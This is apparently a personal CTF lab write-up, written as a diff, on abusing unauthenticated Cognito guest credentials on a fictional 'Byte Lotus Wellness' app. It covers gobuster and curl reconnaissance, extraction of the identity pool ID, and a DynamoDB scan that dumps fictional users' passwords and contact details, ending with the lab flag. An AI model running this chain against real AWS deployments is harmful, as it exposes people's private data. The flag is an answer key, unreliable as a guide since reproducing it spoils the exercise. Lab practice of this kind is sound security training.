@@ -1,0 +1,165 @@
+//Trying gobuster directory scan to find hidden directories . 
+┌──(kali㉿kali)-[~]
+└─$ gobuster dir -u http://complimentary-wellness-app-332173347248.s3-website-us-east-1.amazonaws.com/ -w /usr/share/wordlists/dirb/common.txt
+===============================================================
+Gobuster v3.8.2
+by OJ Reeves (@TheColonial) & Christian Mehlmauer (@firefart)
+===============================================================
+[+] Url:                     http://complimentary-wellness-app-332173347248.s3-website-us-east-1.amazonaws.com/
+[+] Method:                  GET
+[+] Threads:                 10
+[+] Wordlist:                /usr/share/wordlists/dirb/common.txt
+[+] Negative Status codes:   404
+[+] User Agent:              gobuster/3.8.2
+[+] Timeout:                 10s
+===============================================================
+Starting gobuster in directory enumeration mode
+===============================================================
+index.html           (Status: 200) [Size: 1095]
+soap                 (Status: 200) [Size: 0]
+Progress: 4613 / 4613 (100.00%)
+===============================================================
+Finished
+===============================================================
+//nothing useful to be enumerated on
+-------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------                                                                            
+┌──(kali㉿kali)-[~]
+└─$ curl -O http://complimentary-wellness-app-332173347248.s3-website-us-east-1.amazonaws.com/
+Warning: No remote filename, uses "curl_response"
+  % Total    % Received % Xferd  Average Speed  Time    Time    Time   Current
+                                 Dload  Upload  Total   Spent   Left   Speed
+  0      0   0      0   0      0      0      0                             100   1095 100   1095   0      0   2061      0                             100   1095 100   1095   0      0   2061      0                             100   1095 100   1095   0      0   2060      0                              0
+
+┌──(kali㉿kali)-[~] └─$ cat curl_response <!doctype html> <html lang="en"> <head> <meta charset="utf-8" /> <title>Byte Lotus Wellness</title> <meta name="viewport" content="width=device-width, initial-scale=1" /> <style> body { font-family: -apple-system, Helvetica, Arial, sans-serif; max-width: 520px; margin: 60px auto; padding: 0 20px; color: #1c1c1c; } h1 { font-weight: 600; } .card { border: 1px solid #e6e2da; border-radius: 12px; padding: 20px; margin-top: 24px; } .pill { display: inline-block; background: #f3ead9; color: #7a5c2e; border-radius: 999px; padding: 4px 12px; font-size: 13px; } #dashboard { white-space: pre-wrap; font-family: monospace; font-size: 13px; color: #444; } </style> </head> <body> <span class="pill">Byte Lotus Wellness</span> <h1>Your free wellness dashboard</h1> <p>No account needed — we set you up as a guest the moment you arrived.</p> <div class="card"> <div id="dashboard">Loading your dashboard&hellip;</div> </div> <script src="https://sdk.amazonaws.com/js/aws-sdk-2.1500.0.min.js"></script> <script src="app.js"></script> </body> </html>
+// trying to find something on src
+ -------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------   //trying to find aws credentials
+┌──(kali㉿kali)-[~]
+└─$ grep -Ei "IdentityPoolId|Cognito|AWS|dynamodb|TableName|region|IdentityPool|GetCredentialsForIdentity" app.js
+// No login screen on purpose: every visitor gets "free" AWS guest
+// credentials from our Cognito Identity Pool so we can save wellness
+const AWS_REGION = "us-east-1";
+AWS.config.region = AWS_REGION;
+AWS.config.credentials = new AWS.CognitoIdentityCredentials({
+  IdentityPoolId: IDENTITY_POOL_ID,
+AWS.config.credentials.get(function (err) {
+  const dynamodb = new AWS.DynamoDB({ region: AWS_REGION });
+  dynamodb.getItem(
+      TableName: TABLE_NAME,
+ //this confirms that its using Amazon Cognito Identity Pools with guest (unauthenticated) credentials.                                                                          
+ -------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------
+                                                                                                                                   
+┌──(kali㉿kali)-[~]
+└─$ grep -n "IDENTITY_POOL_ID" app.js
+7:const IDENTITY_POOL_ID = "us-east-1:836c0949-292d-485b-b532-52d5ca7bb688";
+13:  IdentityPoolId: IDENTITY_POOL_ID,
+                                                                           
+┌──(kali㉿kali)-[~]
+└─$ grep -n "TABLE_NAME" app.js
+9:const TABLE_NAME = "complimentary-GuestWellnessProfiles";
+47:      TableName: TABLE_NAME,
+                                                                           
+┌──(kali㉿kali)-[~]
+└─$ grep -n "const " app.js
+7:const IDENTITY_POOL_ID = "us-east-1:836c0949-292d-485b-b532-52d5ca7bb688";
+8:const AWS_REGION = "us-east-1";
+9:const TABLE_NAME = "complimentary-GuestWellnessProfiles";
+27:  const el = document.getElementById("dashboard");
+44:  const dynamodb = new AWS.DynamoDB({ region: AWS_REGION });
+                                                                           
+//Identity Pool ID: us-east-1:836c0949-292d-485b-b532-52d5ca7bb688
+DynamoDB Table: complimentary-GuestWellnessProfiles
+
+ -------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------
+// exporting the keys
+export AWS_ACCESS_KEY_ID="YOUR_ACCESS_KEY_ID"
+export AWS_SECRET_ACCESS_KEY="YOUR_SECRET_ACCESS_KEY"
+export AWS_SESSION_TOKEN="YOUR_SESSION_TOKEN"
+export AWS_DEFAULT_REGION="us-east-1"
+
+//verifying the credentials
+
+aws sts get-caller-identity
+
+┌──(kali㉿kali)-[~]
+└─$ aws sts get-caller-identity
+{
+    "UserId": "id:CognitoIdentityCredentials",
+    "Account": "id",
+    "Arn": "arn:aws:sts::332173347248:assumed-role/complimentary-cognito-unauth-role/CognitoIdentityCredentials"
+}
+
+//enumerating the scans
+aws dynamodb scan \
+  --table-name complimentary-GuestWellnessProfiles
+                                                                       
+┌──(kali㉿kali)-[~]
+└─$ aws dynamodb scan \
+  --table-name complimentary-GuestWellnessProfiles
+{
+    "Items": [
+        {
+            "password": {
+                "S": "digitaldetox2026"
+            },
+            "location": {
+                "S": "25.2055,55.2733"
+            },
+            "notes": {
+                "S": "Booked the quiet room for his \"digital detox.\" Checked email twice since writing that."
+            },
+            "guest_id": {
+                "S": "guest-vibe"
+            },
+            "email": {
+                "S": "vibe@hackerholidays.thm"
+            },
+            "phone": {
+                "S": "+1-555-0193"
+            },
+            "name": {
+                "S": "Vibe (Move Fast & Break Things)"
+            }
+        },
+        {
+            "password": {
+                "S": "sunkissed88"
+            },
+            "location": {
+                "S": "25.2048,55.2708"
+            },
+            "notes": {
+                "S": "Posted 47 times in three days. Wants everything tagged #ByteLotus for the algorithm."
+            },
+            "guest_id": {
+                "S": "guest-lambo"
+            },
+            "email": {
+                "S": "lambo@hackerholidays.thm"
+            },
+            "phone": {
+                "S": "+1-555-0142"
+            },
+            "name": {
+                "S": "Lambo (@0xMia)"
+            }
+        },
+        {
+            "password": {
+                "S": "escalation_only"
+            },
+            "location": {
+                "S": "25.2048,55.2708"
+            },
+            "notes": {
+                "S": "If you're reading this, the wellness app's guest role can read every profile, not just its own. THM{fr33_app_fr33_d4t4!}"
+            },
+            "guest_id": {
+                "S": "guest-vip-042"
+            },
+            "email": {
+                "S": "vip042@hackerholidays.thm"
+--tabs
+
+// that succeeds confirmed that the misconfiguration: a guest identity can enumerate records instead of only reading its own.
+ THM{fr33_app_fr33_d4t4!}"
+---------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------
